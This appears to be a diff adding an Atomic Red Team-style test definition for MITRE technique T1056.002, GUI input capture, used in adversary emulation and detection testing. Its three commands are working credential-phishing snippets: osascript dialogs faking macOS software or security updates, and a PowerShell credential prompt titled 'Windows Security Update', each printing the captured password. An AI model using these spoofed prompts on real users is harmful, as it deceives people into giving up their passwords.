@@ -1,0 +1,25 @@
+{
+  "ID": "T1056.002",
+  "Title": "Input Capture: GUI Input Capture",
+  "Description": "This technique covers methods for spoofing legitimate operating system GUI dialogs to trick users into directly entering their credentials, which are then captured by the adversary.",
+  "atomic_tests": [
+    {
+      "title": "AppleScript - Prompt User for Password",
+      "auto_generated_guid": "76628574-0bc1-4646-8fe2-8f4427b47d15",
+      "description": "Uses osascript to display a fake System Preferences password prompt to phish the user's credentials.",
+      "command": "osascript -e 'tell app \"System Preferences\" to activate' -e 'tell app \"System Preferences\" to activate' -e 'tell app \"System Preferences\" to display dialog \"Software Update requires that you type your password to apply changes.\" & return & return  default answer \"\" with icon 1 with hidden answer with title \"Software Update\"'\n"
+    },
+    {
+      "title": "PowerShell - Prompt User for Password",
+      "auto_generated_guid": "2b162bfd-0928-4d4c-9ec3-4d9f88374b52",
+      "description": "Uses PowerShell's PromptForCredential GUI dialog to prompt the user for their Windows password and outputs the captured value.",
+      "command": "# Creates GUI to prompt for password. Expect long pause before prompt is available.    \n$cred = $host.UI.PromptForCredential('Windows Security Update', '',[Environment]::UserName, [Environment]::UserDomainName)\n# Using write-warning to allow message to show on console as echo and other similar commands are not visable from the Invoke-AtomicTest framework.\nwrite-warning $cred.GetNetworkCredential().Password\n"
+    },
+    {
+      "title": "AppleScript - Spoofing a credential prompt using osascript",
+      "auto_generated_guid": "b7037b89-947a-427a-ba29-e7e9f09bc045",
+      "description": "Displays a spoofed macOS security update password dialog via osascript that does not require Apple events permissions, and echoes the captured password.",
+      "command": "PWD_SPOOF=$(osascript -e 'display dialog \"To perform a security update MacOS needs your passphrase.\" with title \"MacOS Security Update\" default answer \"\" with icon stop with hidden answer')\necho $PWD_SPOOF\n"
+    }
+  ]
+}
